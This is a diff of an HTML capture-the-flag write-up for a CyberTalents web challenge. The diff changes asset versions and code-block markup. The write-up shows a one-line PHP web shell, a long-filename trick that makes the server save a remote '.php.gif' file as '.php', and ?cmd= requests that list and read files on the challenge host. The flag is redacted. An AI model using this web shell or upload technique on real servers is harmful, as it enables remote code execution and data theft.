@@ -17,9 +17,9 @@
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
-  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf2">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf2">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf2" defer></script>
   
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-f2up">
@@ -98,58 +98,49 @@
 <p>I created a small PHP command-execution payload and gave the remote file a carefully constructed long name. The generator is provided separately:</p>
 <p><a href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Web/F2Up/scripts/create_payload.sh" target="_blank" rel="noopener noreferrer"><code>scripts/create_payload.sh</code></a></p>
 <p>The payload source is:</p>
-<div class="language-php highlight">
-<span></span><code><span class="cp">&lt;?php</span> <span class="k">echo</span> <span class="nb">system</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s2">"cmd"</span><span class="p">]);</span> <span class="cp">?&gt;</span>
-</code></div>
+<div class="language-php highlight"><pre><span></span><code><span class="cp">&lt;?php</span> <span class="k">echo</span> <span class="nb">system</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s2">"cmd"</span><span class="p">]);</span> <span class="cp">?&gt;</span>
+</code></pre></div>
 <p>This payload is intentionally included as a separate file under <code>payloads/</code>.</p>
 <h3 id="step-2-host-the-file">Step 2 — Host the file</h3>
 <p>I hosted the generated file at a location that provided a direct download URL, then copied its raw URL.</p>
 <p>The URL format was similar to:</p>
-<div class="language-text highlight">
-<span></span><code>https://raw.githubusercontent.com/&lt;user&gt;/&lt;repo&gt;/&lt;branch&gt;/&lt;path&gt;/&lt;long-filename&gt;.php.gif
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>https://raw.githubusercontent.com/&lt;user&gt;/&lt;repo&gt;/&lt;branch&gt;/&lt;path&gt;/&lt;long-filename&gt;.php.gif
+</code></pre></div>
 <p>I replaced the placeholders with the values from my own repository. The URL had to preserve the full filename, including the final <code>.gif</code> suffix.</p>
 <h3 id="step-3-submit-the-url">Step 3 — Submit the URL</h3>
 <p>I pasted the raw URL into the challenge's image URL field and submitted it.</p>
 <p>The application downloaded the remote file. In the tested environment, the saved filename was shortened so that it ended in <code>.php</code>.</p>
 <h3 id="step-4-verify-the-saved-file">Step 4 — Verify the saved file</h3>
 <p>I checked the <code>/images/</code> location and identified the resulting PHP-named file.</p>
-<p></p><div class="language-text highlight">
-<span></span><code>http://&lt;challenge-host&gt;/images/&lt;truncated-filename&gt;.php
-</code></div>
+<p></p><div class="language-text highlight"><pre><span></span><code>http://&lt;challenge-host&gt;/images/&lt;truncated-filename&gt;.php
+</code></pre></div>
 <img width="804" height="247" alt="image" src="https://github.com/user-attachments/assets/ccd8d98d-692c-40c1-a26c-36bc53e8dc1e" loading="lazy" decoding="async"><p></p>
 <h3 id="step-5-confirm-command-execution">Step 5 — Confirm command execution</h3>
 <p>I requested the uploaded file with a harmless working-directory command:</p>
-<p></p><div class="language-text highlight">
-<span></span><code>http://&lt;challenge-host&gt;/images/&lt;truncated-filename&gt;.php?cmd=pwd
-</code></div>
+<p></p><div class="language-text highlight"><pre><span></span><code>http://&lt;challenge-host&gt;/images/&lt;truncated-filename&gt;.php?cmd=pwd
+</code></pre></div>
 <img width="804" height="247" alt="image" src="https://github.com/user-attachments/assets/8d54d828-0632-41e5-825d-fd9b54c86cab" loading="lazy" decoding="async"><p></p>
 <p>Observed output:</p>
-<div class="language-text highlight">
-<span></span><code>/var/www/html/images
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>/var/www/html/images
+</code></pre></div>
 <p>This confirmed that the server was interpreting the uploaded file as PHP and executing the supplied command.</p>
 <p>For convenience, <code>scripts/exploit.sh</code> accepts the shell URL and a command, URL-encodes the command, and sends the request.</p>
 <h3 id="step-6-locate-the-flag-file">Step 6 — Locate the flag file</h3>
 <p>I listed the web root:</p>
-<p></p><div class="language-text highlight">
-<span></span><code>?cmd=ls%20-la%20/var/www/html
-</code></div>
+<p></p><div class="language-text highlight"><pre><span></span><code>?cmd=ls%20-la%20/var/www/html
+</code></pre></div>
 <img width="1442" height="82" alt="image" src="https://github.com/user-attachments/assets/6a2f2b09-5cd0-4ab4-b42b-a208d7d3362e" loading="lazy" decoding="async"><p></p>
 <p>The output revealed a flag file. Its exact name is redacted in this public write-up:</p>
-<div class="language-text highlight">
-<span></span><code>FLAG_&lt;REDACTED&gt;.txt
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>FLAG_&lt;REDACTED&gt;.txt
+</code></pre></div>
 <h3 id="step-7-read-the-flag">Step 7 — Read the flag</h3>
 <p>I read the discovered file from within the authorized challenge environment:</p>
-<div class="language-text highlight">
-<span></span><code>cat /var/www/html/FLAG_&lt;REDACTED&gt;.txt
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>cat /var/www/html/FLAG_&lt;REDACTED&gt;.txt
+</code></pre></div>
 <p>The response contained the challenge flag. <strong>The flag value is intentionally hidden.</strong></p>
 <h2 id="5-final-result">5. Final Result</h2>
-<div class="language-text highlight">
-<span></span><code>FLAG: REDACTED
-</code></div>
+<div class="language-text highlight"><pre><span></span><code>FLAG: REDACTED
+</code></pre></div>
 <h2 id="6-technical-analysis">6. Technical Analysis</h2>
 <h3 id="why-the-attack-worked">Why the attack worked</h3>
 <ul>
